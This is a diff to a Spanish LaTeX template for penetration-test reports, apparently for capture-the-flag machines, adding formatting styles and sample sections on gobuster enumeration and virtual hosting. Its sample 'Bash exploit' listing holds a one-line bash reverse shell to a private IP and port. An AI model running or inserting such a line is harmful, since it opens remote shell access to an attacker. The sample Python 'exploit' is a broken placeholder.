@@ -14,6 +14,7 @@
 \usepackage{parskip} % Para arreglar la forma en la que se manejan los párrafos en el documento.
 \usepackage[figurename=Imagen]{caption} % Para cambiar el nombre del caption donde pone Figura
 \usepackage{ragged2e} % Para jugar con \justifying de cara a cuando hayamos terminado un \centering
+\usepackage{listings} % Para la inserción de scripts
 \setlength{\parindent}{0pt}
 \setlength{\parskip}{0.8em plus 0.5em minus 0.2em} % Establece el espacio entre párrafos. 
 \setlength{\parfillskip}{\parindent plus 1fill}
@@ -29,6 +30,45 @@
 
 % Definición de colores
 \definecolor{rojo}{HTML}{823F31}
+\definecolor{codegreen}{rgb}{0,0.6,0}
+\definecolor{codegray}{rgb}{0.5,0.5,0.5}
+\definecolor{codepurple}{rgb}{0.58,0,0.82}
+\definecolor{backcolour}{rgb}{0.95,0.95,0.92}
+
+\newtcolorbox{definicion}{ % Para los cuadros de definición
+    breakable,
+    enhanced,
+    colback=white,
+    colframe=red!75!black,
+    arc=0mm,
+    boxrule=1pt,
+    leftrule=12mm,
+    fonttitle=\bfseries,
+    coltitle=black!75!black,
+    title=Definición,
+    attach title to upper=\par,
+}
+
+\lstdefinestyle{mystyle}{
+    backgroundcolor=\color{backcolour},   
+    commentstyle=\color{codegreen},
+    keywordstyle=\color{magenta},
+    numberstyle=\tiny\color{codegray},
+    stringstyle=\color{codepurple},
+    basicstyle=\ttfamily\footnotesize,
+    breakatwhitespace=false,         
+    breaklines=true,                 
+    captionpos=b,                    
+    keepspaces=true,                 
+    numbers=left,                    
+    numbersep=5pt,                  
+    showspaces=false,                
+    showstringspaces=false,
+    showtabs=false,                  
+    tabsize=2
+}
+
+\lstset{style=mystyle}
 
 % Adicionales
 \addto\captionsspanish{\renewcommand{\contentsname}{Índice}}
@@ -37,18 +77,32 @@
 \fancyhf{}
 \lhead{\includegraphics[width=4cm, height=1.5cm, keepaspectratio]{\logoUser}}\rhead{\includegraphics[height=1.5cm]{\logoBusiness}}
 \renewcommand{\headrulewidth}{2pt} % Para aumentar el tamaño de la barra
+\renewcommand{\lstlistingname}{Código} % Para cambiar Código en el Código
 
+  % ----------------------------------------------------------------- 
 
 \begin{document} % Inicio del documento
   \cfoot{\thepage} % Para ver la numeración en las páginas
   \begin{titlepage}
     \centering
-    \includegraphics[width=\textwidth]{\logoPortada}\par
+  
+      \begin{figure}[h]
+      \setlength{\fboxrule}{1pt}
+      \fbox{\includegraphics[width=\textwidth]{Imagenes/portatil.png}}
+      \end{figure}
+
+
     {\scshape\LARGE \textbf{Informe técnico}}\par\vspace{0.4cm}
     {\Huge\textbf{\machineName}}
     \vfill\vfill
-    \includegraphics[width=\textwidth]{\logoMachine}
+
+      \begin{figure}[h]
+      \centering
+      \setlength{\fboxrule}{1pt}
+      \fbox{\includegraphics[width=0.7\textwidth]{\logoMachine}}
+      \end{figure}
     \vfill
+
   \begin{tcolorbox}[colback=black!5!white,colframe=black!75!black]
     \centering
     Este documento es confidencial y contiene información sensible.\\No debería ser impreso o compartido con terceras entidades.
@@ -174,7 +228,110 @@
   \clearpage
   \subsection{Enumeración de servidores web}
 
+  A continuación, se representa los resultados obtenidos con la herramienta \textbf{gobuster}, una herramienta de reconocimiento web que se utiliza para identificar tecnologías web que se emplean en un sitio web, tras aplicar un reconocimiento sobre el servicio HTTP corriendo por el puerto 80:
 
+   \begin{figure}[h]
+     \centering
+      \setlength{\fboxrule}{1pt}
+      \fbox{\includegraphics[width=\textwidth]{Imagenes/portatil.png}}
+      \caption{Enumeración del servicio HTTP por el puerto \textbf{80.}}
+   \end{figure}
+
+  En los resultados obtenidos, es posible identificar las versiones para algunas de las tecnologías existentes:
+
+  \vspace{0.4cm}
+  \centering
+  \begin{tabular}{ c | c }
+    \textbf{Tecnología} & \textbf{Versión} \\
+    \hline 
+    PHP & 5.5.38 \\
+    Apache & 2.4.6
+  \end{tabular}
+  \vspace{0.4cm}
+
+  \justifying
+
+
+  Dentro de la información representada, también es posible identificar 2 correos electrónicos, los cuáles podrían ser utilizados de cara a un ataque de \textbf{Phishing}:
+
+  \vspace{0.4cm}
+  \begin{center}
+    \texttt{contact@example.com} \qquad \texttt{contact2@example.com}
+  \end{center}
+
+  El \textbf{Phishing} es un tipo de ataque informático que se utiliza para engañar a las personar y obtener información confidencial como contraseñas, información bancaria o detalles de tarjetas de crédito. El ataque se lleva a cabo mediante el envío de correos electrónicos fraudulentos o mensajes de texto que parecen legítimos y que solicitan al destinatario que proporcione información personal o confidencial.
+
+  \clearpage
+  \subsection{Enumeración de subdominios}
+  Una vez identificado el dominio '\textbf{test.local}' gracias a los correos electrónicos, se procedió a aplicar un ataque de fuerza bruta sobre el dominio principal con el objetivo de identificar subdominios válidos. 
+
+  Una vez finalizado el ataque de fuerza bruta, estos fueron los resultados obtenidos:
+
+   \begin{figure}[h]
+     \centering
+      \setlength{\fboxrule}{1pt}
+      \fbox{\includegraphics[width=0.5\textwidth]{Imagenes/portatil.png}}
+      \caption{Subdominios identificados con \textbf{gobuster.}}
+   \end{figure}
+  
+  Se identificó el subdominio '\textbf{prueba.test.local}' como un subdominio válido. 
+  Este subdominio representó un punto crucial en la auditoría dado que fue a través de este que se consiguió ingresar al sistema mediante la explotación de una vulnerabilidad existente en \textbf{PhpMyAdmin.}
+
+  Cabe destacar que para estos dominios y subdominios fueran accesibles, fue necesario incorporar el siguiente contenido en el archivo '\textbf{/etc/hosts}'
+
+   \vspace{0.3cm}
+   \begin{figure}[h]
+     \centering
+      \setlength{\fboxrule}{1pt}
+      \fbox{\includegraphics[width=0.5\textwidth]{Imagenes/htb.png}}
+      \caption{Contenido del fichero \textbf{/etc/hosts}}
+   \end{figure}
+
+  Esto es así dado que se está aplicando '\textbf{Virtual Hosting}', una técnica utilizada en servidores web para alojar múltiples sitios web en una sola máquina física. Este archivo, se utiliza para asociar el nombre de dominio de cada sitio web con la dirección IP del servidor\dots
+
+  Si no se especifica esta asociación, el servidor web no podrá determinar el sitio web correcto para servir, respondiendo con un error o un sitio web incorrecto.
+
+  \clearpage
+  \section{Recorrido Flexible}
+
+  A partir de este punto, podremos continuar con el reporte en función del escenario que tengamos como exploits, herramientas, escalada de privilegios, etc. 
+
+  A continuación, añado diferentes formas de customizar nuestra presentación para poder representar nuestros hallazgos de una manera muy visual y profesional:
+
+  \subsection{Python Script}
+  \vspace{0.3cm}
+
+  \begin{lstlisting}[language=Python, caption=Exploit Python para la versión vulnerable.]
+    #!/usr/bin/python3
+
+    from pwn import * 
+
+    if __name__ = '__main¨__'
+      print('Hola mundo')
+  \end{lstlisting}
+
+  \vspace{0.4cm}
+
+  \subsection{Bash Script}
+
+  \begin{lstlisting}[language=Bash, caption=Exploit Bash para la versión vulnerable.]
+  #!/bin/bash
+
+  bash -i >& /dev/tcp/192.168.1.69/4444 0>&1
+  \end{lstlisting}
+
+  \subsection{Caja de definición}
+
+  \begin{definicion}
+    LFI (local file inclusion), es una vulnerabilidad de seguridad en aplicaciones web que permite...
+  \end{definicion}
+
+
+  \clearpage
+
+  \section{Resumen y conclusiones}
+
+  Todo chupao, ya no soy un lammer.
 
 \end{document}
 
